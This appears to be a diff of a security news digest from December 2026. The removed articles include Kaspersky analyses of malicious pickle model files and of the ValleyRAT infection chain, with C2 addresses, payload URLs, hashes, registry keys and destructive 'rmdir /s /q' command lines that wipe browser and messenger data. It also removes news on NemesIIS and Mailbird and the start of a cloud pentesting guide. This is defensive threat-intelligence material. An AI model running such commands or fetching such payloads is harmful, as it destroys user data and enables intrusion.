-Sample structure after unpacking
-
-The file contains Python bytecode that loads a Base64-encoded pickle object.
-
-Decoding and loading a pickle object in bytecode
-
-The pickle object itself is decoded with base64.b64decode and loaded with pickle.loads. Once we decode the original pickle string from Base64, we can analyze its instructions with the pickletools module mentioned earlier.
-
-Instructions in the loaded pickle object
-
-We can see the builtins.exec function and a string containing the malicious payload pushed onto the stack.
-
-Decoding the string reveals a script that loads shellcode into the current process’s memory and creates a thread to execute it. The shellcode itself is Base64-encoded.
-
-Final loader script
-
-The shellcode downloads the payload from http[:]//125.34.198.147/XYFf and executes it.
-
-In addition to samples that store the shellcode directly in the script itself, we found versions that download it from external servers (for example, MD5: AE1B5A9A2AB8EE6CDD4C6F24F1F4105F).
-
-Code from the sample that downloads shellcode from external servers
-
-The script downloads AES-encrypted, Base64-encoded shellcode from http[:]//114.116.227.194:10000/1.txt and injects it into the current process’s memory.
-
-Pickle-based droppers
-
-This group contains pickle files designed primarily to inject and run a malicious payload in process memory, and ultimately infect the system. The payload may be written to disk in advance in encrypted form. In that case, the loader decrypts it at startup and places it in memory. Alternatively, the loader connects to a remote server, retrieves the code, unpacks it, and runs it. Both methods let attackers slip malicious code past traditional file integrity checks.
-
-First group: shell scripts in pickle files
-
-Samples in this group use os.system to run a shell script that downloads and executes the next stage. These scripts target Linux and don’t pose a threat to Windows systems.
-
-One example is a pickle file (MD5: ED16139DACE781005041578AE0D760EF) that can download a shell script in two ways.
-
-Pickle file bytecode
-
-The script first tries to download the next stage with curl; if that fails, it tries again with Python. The file is downloaded from http[:]//5.78.73.122:81/private/bins.sh, saved as /tmp/.9qi7xr, and executed immediately. Ultimately, the victim’s computer ends up running a crypto miner from the PoeLLM family.
-
-Second group: downloading a Python-based second stage
-
-This group covers pickle files that use the exec and eval functions to run malicious Python payloads.
-
-The sample with MD5 hash F874AA1036DFE0CF6D9968E11943B012 downloads a malicious Python payload from https[:]//eozlys11waso3oz.m.pipedream.net and runs it with eval.
-
-Sample bytecode
-
-Human-readable version of the payload download code
-
-Another sample, with MD5 hash 07B9E2B8BE3BD690683EF0647C3B2034, runs Python code downloaded from https[:]//tog.re/shuuush.
-
-Bytecode for this sample
-
-The sample with MD5 hash 024165B73797E5231A8802BB3CB96175 downloads an executable (.exe) file from http[:]//xj39k2update.pythonanywhere.com/a08d2hd8a2ha8dha22h8a0dda0dja02nmdai and launches it with subprocess.Popen.
-
-Code for this sample
-
-Finally, the sample with MD5 hash 46D511A60A1877E1A26684338CF6A3D1 runs Python code downloaded from https[:]//pastebin.com/raw/sVvZph7V. This one is a proof of concept created to demonstrate the execution of potentially malicious code. The payload itself is not malicious.
-
-Malicious pickle file statistics for January through November 2026
-
-Month
-
-Number of detections triggered on user devices
-
-Number of unique malicious pickle files
-
-January
-
-198
-
-29
-
-February
-
-1361
-
-154
-
-March
-
-322
-
-50
-
-April
-
-249
-
-66
-
-May
-
-301
-
-36
-
-June
-
-319
-
-81
-
-July
-
-1059
-
-513
-
-August
-
-1747
-
-599
-
-September
-
-469
-
-133
-
-October
-
-536
-
-128
-
-November
-
-1026
-
-288
-
-Our products detect every sample discussed in this article, including those in the statistics, as Trojan.Python.Agent.gen.
-
-Conclusion
-
-Major language model providers are gradually moving away from pickle in favor of safer formats such as JSON and safetensors. Yet our research shows that pickle is still very much part of attackers’ toolkit for building complex code execution chains. That’s why you need to carefully inspect every pickle file you download from a third-party source. The latest versions of Kaspersky home and business products, such as Kaspersky Premium and Kaspersky Endpoint Security, effectively detect threats in both standalone pickle files and programs packaged with PyInstaller.
-
-Indicators of compromise
-
-Reverse shells in AI models
-
-24299F5060A6236FF88AB2057F37CCAE 136.243.156.120[:]53252 991B5A9910DD0897672F677135A9EE6E 136.243.156.104[:]24829 129D8504B6C2DCACC2D58AD24183F28E 136.243.156.104[:]27303 F984E24930ED6FB4F94BE93C60C84A48 128.204.218.63[:]61844 D9D8F097970610F8C1CB654F2FA2CDA4 91.185.189.19[:]61844 3F6A7475CCE2DC7D19BC393F4EB86207 192.248.1.167[:]4242 F27B50DE271E886B0AB2EB426144BE4D 192.248.1.167[:]80 EA5927F1D03A5E9CF1F4D140E9987FA1 192.248.1.167[:]4242
-
-Shellcode in PyInstaller files
-
-Stored in the executable script
-
-78AED7B0705EE345F927D96F0E2C6F81 http[:]//125.34.198.147/XYFf 1D5A933BD2E5C0FFBAA1BBA5A8085F3A http[:]//10.96.137.135/NVXa A4BE55834E30D708806F414431C8D2A6 http[:]//192.168.230.158/XZt7 CDC3D3710199EAC37EC8711A0B22498D http[:]//192.168.10.141/QrFT
-
-Downloaded from external servers
-
-AE1B5A9A2AB8EE6CDD4C6F24F1F4105F http[:]//114.116.227.194:10000/1.txt ACB196B12DA39568E5260B54AA98440E http[:]//114.116.227.194:10000/1.txt AFAA2A54406B645E140A72CC6EDE8FD2 http[:]//47.105.186.146:8080/shell.txt 7A430925EC0A659F10951AB1AFD77267 http[:]//20.239.69.211:8001/test.html 44B8D4C1EC0C96876EB2C88A0E2B746F http[:]//47.112.242.70/code.txt 2B5748D1EE64A2AE2197E6E512EBA7AA http[:]//42.193.97.228/shellcode.txt 8F7F73004A1B6831AC40A18DD8394A7D http[:]//8.140.31.4/a.html 10C50C794103CACDF73E9197DCD21CB3 http[:]//49.234.67.167/d41d8cd98f00b204e9800998ecf8427e.html F11E538C403C773B86B774E06542F846 http[:]//10.26.140.216:80/2.txt 49F1336D3E739947E825DF8DB0031376 http[:]//10.10.10.137:8000/shellcode.bin C498087E04E8D188F659E3AFD4A3B94E http[:]//192.168.206.150/payload.txt
-
-Shell scripts in pickle files
-
-ED16139DACE781005041578AE0D760EF http[:]//5.78.73.122:81/private/bins.sh 0577DC67598587CB042F3F2E3F4B611D http[:]//43.156.213.200:8899/u6rs/mr3045/cb?m=MARK&calc=42×101 00D3E394A6772D1CE995CF144B253773 http[:]//217.76.63.67:81/private/manager 68F8BF43CF72CDB0EF78EC6B21607B9F http[:]//217.76.63.67:81/private/manager D0171AD9A0A2C3DA0EAA361BE90A53C4 http[:]//217.76.63.67:81/private/manager D227F21791EED8E6C65D206C61897F01 http[:]//217.76.63.67:81/private/manager 23304394A31721B54DB7265C5C53E75F http[:]//155.94.155.111:81/private/manager C2B8A998030188C68CBD3DA27D83BDE4 http[:]//155.94.155.111:81/private/manager
-
-Downloading a Python-based second stage
-
-F874AA1036DFE0CF6D9968E11943B012 https[:]//eozlys11waso3oz.m.pipedream.net 07B9E2B8BE3BD690683EF0647C3B2034 https[:]//tog.re/shuuush 024165B73797E5231A8802BB3CB96175 http[:]//xj39k2update.pythonanywhere.com/a08d2hd8a2ha8dha22h8a0dda0dja02nmdai 46D511A60A1877E1A26684338CF6A3D1 https[:]//pastebin.com/raw/sVvZph7V
-
 ### [Booz Allen warns widening gap between autonomous AI cyberattacks and enterprise defense readiness](https://news.google.com/rss/articles/CBMiygFBVV95cUxQbks4TktxVU54ZXQyM2daQlBtZC1KQldrZkJDY1Bhc25RZ3NnYmZ3MWVTVzU5bjFtMVFic3h6NTdaRmlxMTlFRmdBcWJLVXF1c1FzcFFLVGo1cWVkbmZuR01oNzc3WjlYVzA3S1VvU05RZTBOSWZYaUMwQ1pDM192Y0pRSzJsclRnbGswOU1LWmVBcXBqR2ZlVFlyZWxybjlMWkNTaTdxMGNVaHpzZ2RmV0ZsVU1wMkFJeHpYQU9DXzdKWnJzc1EzWktR?oc=5)
 2026-12-16 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
@@ -25710,14 +23716,6 @@ Mitigation
 Because sender familiarity is not a reliable indicator in this industry, the most effective defenses focus on verifying the content of a request rather than the identity of whoever sent it. Any new payee or change to wire instructions, bank account details, or closing paperwork should be confirmed by phone, using a number already on file or obtained independently of the email, regardless of how credible the message appears. A second channel matters because the email account itself may be controlled by the threat actor. FBI guidance recommends verbal verification of wire instructions, ACH account changes, and new beneficiaries, and advises treating any request to change payment instructions as fraudulent until verified.
 
 Finally, organizations should write down a response plan before it is needed, with contacts at their bank, the receiving bank, the FBI, and IC3 (the FBI’s Internet Crime Complaint Center). Speed matters, because recovery odds are higher when the receiving bank is alerted within a couple of days. Victims should contact their financial institution immediately and file an IC3 complaint regardless of the amount lost.
-
-### [Security vendor Trend Micro’s Japanese operation succumbs to NemesIIS attack](https://www.theregister.com/security/2026/12/16/security-vendor-trend-micros-japanese-operation-succumbs-to-nemesiis-attack/5316920)
-2026-12-16 · The Register Security · TrendAI
-Evidence: press · single source · full text
-
-> We’re asking because security vendor Trend Micro has fallen victim to an attacker who exploited the so-called NemesIIS bug, the critical-rated flaw in Microsoft’s IIS and
-
-What’s the best metaphor here? A plumber with a leaky tap? Shoemaker’s children running around barefoot? Or perhaps a Reg reader with flaky Wi-Fi at home? We’re asking because security vendor Trend Micro has fallen victim to an attacker who exploited the so-called NemesIIS bug, the critical-rated flaw in Microsoft’s IIS and .NET Framework. On Tuesday, the Tokyo-headquartered company revealed unknown attackers exploited the flaw on one server and gained access to a partner portal. The attacker stole partner company names, usernames, email addresses, and passwords. The security company quickly changed all partners’ passwords and says it has found no unauthorized logins. Other Trend Micro customers may have something to worry about, too, as machine translation of the company’s announcement states “some customers” are also impacted. The document also includes a request for customers to consider changing any passwords they re-use, and to be careful of suspicious emails that might be impersonation attempts. While it’s obviously embarrassing for a security company to get hacked, this incident is also an example of how hard it is to defend infrastructure these days because Trend Micro says it identified “over 50,000 assets” that are susceptible to NemesIIS attacks and “immediately implemented defensive measures.” The post says Trend Micro also “detected and contained attack attempts at an early stage.” The company might take a little comfort in the fact that it is far from alone in having been nipped by NemesIIS. On Wednesday, rival security outfit Huntress said it’s spotted 2,945 organizations fall victim to attacks. Organizations including NASA and the US Department of Energy have also been the target of successful exploitation attempts. The outlook is grim for the unpatched because researchers have detected a worm named NemesIIS Autohunt that automates the process of finding exposed systems and then infecting them. ®
 
 ### [AI Attack Tools are Making Margin Calls on Tech Debt](https://krebsonsecurity.com/2026/12/ai-attack-tools-are-making-margin-calls-on-tech-debt/)
 2026-12-16 · Krebs on Security
@@ -26294,14 +24292,6 @@ Searchlight Cyber: NemesIIS technical write-up
 Microsoft: Critical ASP.NET/IIS vulnerabilities, exploitation, mitigation and Defender guidance (machine-key rotation)
 
 Datadog Security Labs: NemesIIS exploitation and detection
-
-### [Mailbird tells Windows users to reinstall OS after malware found in official downloads](https://www.theregister.com/security/2026/12/15/mailbird-tells-windows-users-to-reinstall-os-after-malware-found-in-official-downloads/5316702)
-2026-12-15 · The Register Security
-Evidence: press · single source · full text
-
-> However, Mailbird is recommending that customers whose computers were infected go one step further and perform a clean installation of Windows, since removing the malware...
-
-Email client maker Mailbird is advising some Windows users to reinstall their operating system after hackers slipped malware into its official software downloads and in-app updates. In a security advisory, the company said Windows x64 installation and update packages for version 4.38.2 of Mailbird Next, its newer email client, had been modified to include malware. The dodgy downloads and their legitimate counterparts both carried the 4.38.2 version number, so running that version doesn't necessarily mean a user's machine is infected. Mailbird says it has notified all potentially affected customers, but hasn't said how many there are and didn’t respond to The Register’s questions. Mac and mobile users escaped the attack. The company released version 4.39.1, which automatically checks for and removes the identified malware and displays an in-app security alert if it finds anything nasty lurking on the machine. However, Mailbird is recommending that customers whose computers were infected go one step further and perform a clean installation of Windows, since removing the malware doesn't rule out the possibility that attackers made other changes to their machines. The malware appears to have given whoever was behind the attack a foothold on infected computers rather than being designed specifically to pilfer emails. "It was a broad access malware and not specifically targeting Mailbird email/data," the company said. "We cannot confirm whether that potential access was used on any individual computer." Affected customers are also being advised to change passwords for email and other sensitive accounts from a separate, trusted device, revoke active sessions and app passwords where possible, and review which applications have access to their accounts. Mailbird said it removed the compromised downloads from their original URLs and notified Cloudflare and the relevant DNS providers in an effort to disrupt the malware's communications. The company has also published two domains associated with the malware and the SHA-256 hash of the tampered installer to help enterprise security teams identify potentially compromised machines. It cautioned, however, that connections to the primary malware domain aren't necessarily evidence of data theft, and that an absence of such connections in logs doesn't rule out compromise. While Mailbird says it has investigated the root cause of the incident, reverse-engineered the malware, and introduced additional security measures, it hasn't publicly explained how the attackers were able to tamper with its software packages in the first place, or how long the malicious downloads were available. Mailbird did not respond to The Register's questions. For Mailbird, customers who dutifully kept their software up to date, the prospect of reinstalling an entire operating system as a result is a particularly bitter pill to swallow. ®
 
 ### [Introducing Pwned Rewind: Your Data Breach History in Review](https://www.troyhunt.com/introducing-pwned-rewind-your-data-breach-history-in-review/)
 2026-12-15 · Troy Hunt
@@ -27606,250 +25596,6 @@ Protection
 Symantec's CBX platform combines behavioral blocking, application control, intrusion prevention, credential protection and data protection, which address the behaviors described in the paper. The whitepaper lists the relevant controls in detail.
 
 Learn more about this threat in our comprehensive whitepaper: Machine Speed: AI-Assisted Attacks in the Wild.
-
-### [Tracking Silver Fox in Belarus: from messenger phishing to ValleyRAT](https://securelist.com/tr/valleyrat-targets-belarus/122281/)
-2026-12-15 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> This suggests the attackers are using off-the-shelf malware without modifying it or tailoring it to specific regions
-
-Introduction
-
-In October 2026, while monitoring active threat groups, we spotted a suspicious infection chain: phishing over Telegram followed by the deployment of ValleyRAT, a remote access Trojan typically linked to the Silver Fox group.
-
-What stands out is where the victim is located. Earlier Silver Fox campaigns hit several Asian countries and Russia; this time, the victim was in Belarus.
-
-The infection starts with a phishing message on Telegram. The message contains a ZIP archive with a malicious shortcut (LNK) file. When opened, the shortcut runs an obfuscated PowerShell command that kicks off the first stage of the infection. The initial payload then gains persistence in the compromised system and starts a multi-stage download process that ends with ValleyRAT being deployed.
-
-Interestingly, we found a similar infection chain on victim hosts in China, though we saw no Telegram phishing in those cases. This suggests the same multi-stage loading scheme may be used across regions and with different initial access vectors.
-
-Technical details
-
-Telegram phishing
-
-Using Telegram as a delivery channel fits Silver Fox’s known TTPs. The group has previously been reported to contact victims through messaging apps such as Telegram, WeChat, QQ, and WhatsApp, and to spread malware through those same apps.
-
-In the case we investigated, the infection began when the victim opened a malicious archive received on Telegram, named “срочный заказ на закупку.zip” (“urgent purchase order.zip”). The archive contained a malicious LNK file that, when opened, runs obfuscated PowerShell code to download and install the initial payload.
-
-Initial payload delivery
-
-The PowerShell code is obfuscated with reversed strings:
-
-Obfuscated PowerShell code
-
-Deobfuscated PowerShell code
-
-The code downloads the malicious archive Yonhu-55.zip from the C2 server at 82.23.246[.]75, extracts it to $env:APPDATA\Adobe\, and runs these executables:
-
-$env:APPDATA\Adobe\chgport.exe
-
-$env:APPDATA\Adobe\vmtoolsd.exe
-
-DLL sideloading
-
-The archive contains many files, most of which are icons. The attackers most likely added them to complicate analysis during incident response.
-
-Contents of the Yonhu-55.zip archive
-
-The files of interest are as follows:
-
-chgport.exe: a legitimate signed component of Tonghuashun software (elf.exe) from Hithink RoyalFlush Information Network Co., Ltd. The attackers use it to sideload the malicious LoggerCollector.dll module.
-
-LoggerCollector.dll (MD5 C49E92F2C497DF4D60E9C20077A0124A): a malicious module that loads shellcode from the BBC.bin file and executes it in memory.
-
-BBC.bin (PW.bin in some cases): a file containing encrypted shellcode that loads the Silver Fox backdoor.
-
-vmtoolsd.exe: a legitimate VMware Tools process signed by VMware, Inc. The attackers use it to sideload the malicious gmodule-2.0.dll.
-
-gmodule-2.0.dll (MD5 BAE3B3B21B3BC5D97D8EC37E2D897379): a malicious module that sets up persistence for LoggerCollector.dll by adding chgport.exe to autorun.
-
-Gaining persistence
-
-When launched, vmtoolsd.exe, which is vulnerable to DLL sideloading, loads the malicious gmodule-2.0.dll. The module’s main job is to add chgport.exe to autorun via the registry.
-
-Registry_key: "SOFTWARE\Microsoft\Windows\CurrentVersion\Run" Registry_value_name: "ChgUpSvc" Registry_value: "[current_directory]\chgport.exe"
-
-The registry value name varies from sample to sample. In the example above, it’s ChgUpSvc.
-
-The malicious loader
-
-When chgport.exe runs, it loads LoggerCollector.dll into memory. The library then loads shellcode from BBC.bin, decrypts it using XOR with the key 0x14, and injects it into rundll32.exe through process hollowing. The file name in the LoggerCollector.dll code is obfuscated and assembled piece by piece.
-
-How LoggerCollector.dll builds the BBC.bin file name
-
-BBC.bin shellcode
-
-When executed, the shellcode first resolves API functions from Ntdll.dll and Ws2_32.dll by hash, then connects to 137.220.155[.]23 on port 8088. The shellcode has a built-in C2 configuration typical of ValleyRAT, starting with the marker odaktomk:
-
-C2 configuration
-
-The shellcode sends a short handshake request 32\0 to the C2 server and then downloads exactly 307,214 bytes of data. It skips the first 14 bytes, XOR-decrypts the rest with the key 0x9d, and runs the result. Once decrypted, the data turns out to be second-stage shellcode.
-
-Downloading second shellcode from the C2 server
-
-Second shellcode
-
-The payload downloaded from the C2 server is a shellcode with an embedded PE file. The shellcode extracts and loads this PE file. In our case, the file was myABC.dll, the initial ValleyRAT module. Like the first shellcode, the second one starts by dynamically resolving API functions. It then locates the PE file stored right after its own code. The PE file’s wrapper contains the string load, which names the exported function to call later.
-
-The shellcode prepares the PE image for mapping into memory:
-
-Validates the PE headers
-
-Allocates a SizeOfImage-sized memory region with PAGE_EXECUTE_READWRITE permissions for the image
-
-Copies the headers and section data to the corresponding virtual addresses
-
-Loads the required system DLLs and resolves imported functions
-
-Executes TLS callbacks
-
-Calls DllMain()
-
-Looks up the export named load and returns its resolved address as return_function
-
-Execution then returns to the BBC.bin shellcode, which calls the exported load function at the address stored in the return_function variable. This runs myABC.dll.
-
-myABC.dll: the Online module of the ValleyRAT (Winos 4.0) backdoor
-
-myABC.dll is ValleyRAT’s so-called Online module. Its main job is to update the C2 configuration and fetch the main ValleyRAT module, Login, from the C2 server. The Login module is stored in the following registry key, either as-is or wrapped in shellcode:
-
-HKEY_CURRENT_USER\Console\0\d33f351a4aeea5e608853d1a56661059
-
-myABC.dll also checks the following registry key for ValleyRAT C2 configuration data:
-
-HKEY_CURRENT_USER\Console\IpDate
-
-This configuration is shared by all backdoor modules and is initially saved to the registry by the Login module. If myABC.dll finds a configuration in the IpDate key, it uses it.
-
-myDCB.dll: main ValleyRAT module
-
-myABC.dll downloads shellcode from a remote server and runs it; the shellcode contains an executable named myDCB.dll. Similarly to the previous stage, the shellcode extracts myDCB.dll and loads it into memory. This is the main module of ValleyRAT, an espionage backdoor. Its capabilities match previously documented versions of ValleyRAT, with no significant differences. These include:
-
-Collecting system information
-
-Communicating with the C2 server
-
-Updating the C2 configuration
-
-Executing attacker commands
-
-Downloading additional modules
-
-Clearing Windows event logs: Application, Security, System
-
-Restarting the current process
-
-Shutting down and restarting the system
-
-Taking screenshots
-
-Downloading and running files from a remote server
-
-Deleting Telegram, QQ and browser data
-
-Collecting QQ and TIM user credentials and sending them to the C2 server
-
-Bypassing UAC
-
-Although the victim was in Belarus, we found no backdoor functions designed to collect data from region-specific services. Nor did the attackers disable the functions that collect data from QQ and TIM, services that aren’t widely used in Belarus. This suggests the attackers are using off-the-shelf malware without modifying it or tailoring it to specific regions.
-
-Part of the infection chain execution graph in Kaspersky Cloud Sandbox
-
-Attacker infrastructure
-
-We identified the following IP addresses controlled by the attackers:
-
-IP address
-
-Country/territory
-
-Purpose
-
-82.23.246[.]75
-
-Singapore
-
-Initial payload delivery
-
-137.220.155[.]23
-
-Hong Kong
-
-ValleyRAT C2 server
-
-134.122.130[.]202
-
-Japan
-
-ValleyRAT C2 server
-
-134.122.128[.]145
-
-Japan
-
-Initial payload delivery
-
-82.23.246[.]75 was also used to deliver the initial payload in incidents outside Belarus as shown below.
-
-Investigation graph: 82.23.246[.]75
-
-Our telemetry ties 134.122.128[.]145 to the attack on the Belarusian organization; this address was used to deliver the initial archive as well (see below).
-
-Investigation graph: 134.122.130[.]202
-
-Conclusion
-
-This activity is another example of ValleyRAT being deployed through a multi-stage infection chain. The chain involves Telegram phishing, launching malicious LNK files, the use of obfuscated PowerShell scripts, registry-based persistence, DLL sideloading, API resolution by hash, and manual DLL mapping in memory.
-
-ValleyRAT is used by multiple groups, but several aspects of this particular activity match previously reported Silver Fox operations, so we attribute it to Silver Fox with medium confidence.
-
-The choice of victim is notable. Silver Fox mainly targets Asian countries, and we have previously reported on its campaigns against Russia. This time, the target was an organization in Belarus, which may signal that the attackers’ interests are shifting toward Eastern Europe.
-
-During the investigation, we also found a similar infection chain on victim hosts in China. It differs from the Belarus attack only in how the initial payload was delivered: we saw no signs of Telegram phishing in those incidents.
-
-In addition, analysis of the final payload, myDCB.dll, revealed no changes which could suggest that the attackers tailor their tools to specific victims or regions. Its functionality matches previously documented versions, including collecting data from messaging apps that are popular in Asia but not widely used in Belarus. This suggests that the attackers are using off-the-shelf malware. The initial delivery mechanism, however, may vary by campaign or victim.
-
-Even so, the observed geography of the attacks points to the attackers widening their focus. Continued monitoring of samples, variants of the multi-stage loading scheme, C2 infrastructure, and victim data will help show whether this geographic pattern reflects a broader shift in targeting.
-
-Detection by Kaspersky solutions
-
-Kaspersky solutions such as Kaspersky Next EDR Expert and Kaspersky Anti Targeted Attack (KATA) successfully detect the malicious activity in this attack.
-
-Persistence was achieved the classic way: by modifying the registry’s autorun keys. The attackers added the payload to HKCU\Software\Microsoft\Windows\CurrentVersion\Run so it runs at every reboot or user sign-in. This activity is detected by the autorun_keys_modification_via_registry rule.
-
-autorun_keys_modification_via_registry Tap to previewTap to hide
-
-Injection of malicious code into a legitimate process via process hollowing is detected by analyzing code injection events. Process hollowing means starting a legitimate process in a suspended state, removing its original code from memory, and replacing it with a malicious payload before resuming execution. This technique is detected by the unusual_code_injection_to_legitimate_process and rundll32_start_without_parameters rules.
-
-unusual_code_injection_to_legitimate_process Tap to previewTap to hide
-
-Malicious activity in network traffic is detected by Kaspersky Anti Targeted Attack (KATA). ValleyRAT backdoor activity over TCP is detected by the Backdoor.Agent.TCP.C&C rule.
-
-Alert on ValleyRAT communicating with its C2 server
-
-Indicators of compromise
-
-More information about this threat, including analytical data on indicators of compromise, is available to Kaspersky Threat Intelligence Portal subscribers.
-
-File hashes
-
-LoggerCollector.dll c49e92f2c497df4d60e9c20077a0124a 531fe193e72c03a77f2395527cab33e4 b5da29b2c80fe13de471fc928b101831 d3a2af4c2dd4d90dffe06f6464cbc42e 37125a078c8d418271e829ba565b1787 aee0ce75a10c164ae4735a4a94ac394d gmodule-2.0.dll bae3b3b21b3bc5d97d8ec37e2d897379 836e62f8b5a9c29611d941ded67f2967 df0294c002c983e67644dd3bac81a108 8c54d8bd1012d9cfed263b1217072cf4 b260a6e08b05a00cc7b7797b6bc5fb26 6bd5ed4dd87fa4d28394fb6793aecc5a 1d4d2407ffc8626d8f92a164b2dec0cf PW.bin 4915b429a51317267866b530525c7003 BBC.bin 29e0e4adda7ccc00f6fc83cf9724b6fa
-
-File paths
-
-С\Users\User\AppData\Roaming\adobe\ C:\ProgramData\NTKeyFile.txt C:\ProgramData\KeyFile.txt
-
-Registry keys
-
-\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\ChgUpSvc \SOFTWARE\Microsoft\Windows\CurrentVersion\Run\CaSShgSUpSvcs HKEY_CURRENT_USER\Console\0\ HKEY_CURRENT_USER\Console\1\ HKEY_CURRENT_USER\Console\0\d33f351a4aeea5e608853d1a56661059 HKEY_CURRENT_USER\Console\IpDate HKEY_CURRENT_USER\Console\IpDates_info HKEY_CURRENT_USER\Console\IpDateSpecial
-
-Command lines
-
-cmd.exe /c RunDll32.exe InetCpl.cpl,ClearMyTracksByProcess 255 cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\Microsoft\Edge\User Data\Default” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\Microsoft\Skype for Desktop\Local Storage” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\Telegram Desktop\tdata” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\Tencent\QQBrowser\User Data\Default” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\Mozilla\Firefox\Profiles” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\Google\Chrome\User Data” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\SogouExplorer\Webkit\Default\Cache” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Local\360Chrome\Chrome\User Data\Default” cmd.exe /c rmdir /s /q “%userprofile%\AppData\Roaming\360se6\User Data\Default”
-
-Network indicators
-
-C2 82.23.246[.]75 137.220.155[.]23 134.122.130[.]202 134.122.128[.]145 URL hxxps://gitee[.]com/standar/plug-in-2/raw/master/QQGame[.]exe
 
 ### [Booz Allen Hamilton (BAH) Unveils AI Cyber Defense Index As Attack Tools Outpace Defense](https://news.google.com/rss/articles/CBMimwFBVV95cUxNSWs2RkNZTm5GNUFYTXFqQnZ2bXlGc2h1bzF4eXNpSnBqVnZlWG80Z29QZ1NUeUk2RzUwWU5wTXhxZTY0SmEwTVpMUEFBdkhRZVBYZUtrZExHRnFMWTd4SmRGbHFpWW5XdFZFbllFWDZZV1h2U2FCcGJ4X1dnVmFxOFZRbENKVWllZDhVVG5GRHZQRVdZZTIxUkdPRQ?oc=5)
 2026-12-15 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -30012,400 +27758,6 @@ The government is also making it easier for officers to obtain evidence during i
 The UK remains a popular target for cybercriminals and state-sponsored actors and could come under fire next year as it hosts the presidency of the G20.
 
 In November, the government’s Department of Work and Pensions (DWP) was forced to take key welfare services offline after it came under attack.
-
-### [The cloud’s External layer: how pentesters cross the first trust boundary](https://securelist.com/how-pentesters-cross-the-first-trust-boundary/122280/)
-2026-12-14 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> Attacker models for the cloud’s External layer External attacker without an account This model is most relevant to private corporate clouds, where self-registration isn’t available
-
-In our previous post, we covered the basics of cloud infrastructure, dividing it into three layers: External, Overlay, and Underlay. We also explained how penetration testing exposes real risks to the whole platform, from leaks of other customers’ data and hijacked IAM service accounts to a breakout into the provider’s control plane.
-
-Now we turn to the External layer and how an ordinary customer can breach the first trust boundary: break out of their own resource and reach the service runtime, someone else’s object (such as another user’s S3 bucket), an IAM service account, or an internal infrastructure component.
-
-Disclaimer: This post is provided for informational purposes only and should not be taken as encouragement to act. Any research into a provider’s infrastructure requires their official consent and must stay within the approved testing scope.
-
-Pentesting the External layer boils down to answering a few basic questions:
-
-What data does the provider service under assessment accept from users (parameters, resource IDs, links, configurations)? For example, when a customer creates a virtual machine (VM), they provide its name and a disk snapshot ID. That tells the pentester which fields they can manipulate.
-
-Which component processes this data (the compute orchestrator, for example)? On whose behalf does it act (the provider’s service role)? And whose target object does it end up accessing: one owned by the user, another customer, or the provider (for example, someone else’s disk snapshot or a system one)?
-
-Where exactly should the system check whether the current tenant is authorized to access this object? In the example mentioned above, the snapshot ownership check should run either at the API gateway, when the request arrives, or in the orchestrator itself, before it starts deploying the disk.
-
-Once you can answer these questions precisely, the cloud service is no longer a black box. What emerges is a clear chain of components that, for example, create and maintain a managed service. User data, resource IDs, and service account tokens travel along this chain. Where these components meet is where critical access control flaws most often arise.
-
-Glossary
-
-As usual, before we dive in, here are a few complex terms used in this article.
-
-Show definitions
-
-Management ingress is customer input that changes the configuration or state of cloud resources throughout their lifecycle, from YAML manifests and JSON parameters in API requests to settings for extensions, network bindings, node types, and backups.
-
-Public data ingress is the name for the interfaces customers use to interact with a deployed, running cloud service: a PostgreSQL connection port, the S3 API, message brokers, an SQL console, a serverless function’s HTTP endpoint, or a Kubernetes Ingress controller. What users send here isn’t resource configuration but the data the product handles in normal operation.
-
-Provider-mediated processing is the scenario when a customer submits a URL, archive, backup, image, or other artifact, and the platform’s own components download, unpack, convert, scan, restore, or run it, even before the guest OS starts.
-
-Provider wrapper is the name for the components a provider builds around a base product to turn it into a managed service: authentication, billing, quotas, management agents, backup, monitoring, and internal APIs. Customers see only these components’ interface in the control panel, not the inner workings, yet those inner workings often define the real trust boundaries.
-
-Bootstrap credentials are temporary credentials a component receives at initialization to connect to the cloud control plane and obtain permanent ones.
-
-Upstream components are the original open-source components a provider builds its service on, such as OpenStack, Kubernetes, or PostgreSQL, before any provider modifications. An upstream vulnerability is a flaw in such a component’s source code, as opposed to one in the provider wrapper.
-
-Golden image is a preconfigured reference VM or container image used as a template for deploying new service instances.
-
-Worker is a background task handler that runs platform operations asynchronously: it imports images, restores backups, and converts files. A worker is a process or service, not a separate machine; a single node can run dozens of them.
-
-Node is a physical or virtual machine that runs pods and containers. Container-to-node escape is a typical way to cross an isolation boundary.
-
-Operator is a Kubernetes automation component that manages the lifecycle of applications or platform resources with no human involvement. It monitors their state and performs the required operations. A privileged operator has elevated permissions, so compromising one is especially dangerous.
-
-Metadata service (IMDS) is an internal cloud service that a VM or container can reach at a special address. It provides information about the environment and often issues temporary service account tokens. A classic target of SSRF attacks (server-side request forgery).
-
-Insecure direct object reference (IDOR) is a vulnerability where a service checks whether a user may invoke an operation but not whether the target or related object belongs to them. In the cloud, it most often shows up in operations that link several resources: attaching a volume, restoring a backup, creating an image from a disk.
-
-Managed instance is a ready-to-use PaaS (platform as a service), such as a database, message broker, or cluster node. The provider handles updates, scaling, backups, and fault tolerance, leaving the customer to configure the product and work with the data.
-
-Managed Kubernetes is a cloud service where the provider deploys and maintains the cluster’s control plane, and the customer just runs containers and applications on it. Popular examples include Amazon EKS, Google Kubernetes Engine (GKE), and Microsoft Azure AKS.
-
-Let’s also revisit a few specialized terms from the introductory post
-
-Trust boundary is a transition between zones with different levels of trust. What makes a boundary real is enforcement: authentication and authorization (IAM, RBAC), isolation (virtualization, containerization, network segmentation), cryptography (mTLS), input handling, and other controls.
-
-Tenant is a logically isolated unit within a cloud platform (think of a renter in an apartment building). A tenant can be, for example, a user (such as an organization), a separate project or account in the cloud, or another unit of administrative and resource isolation.
-
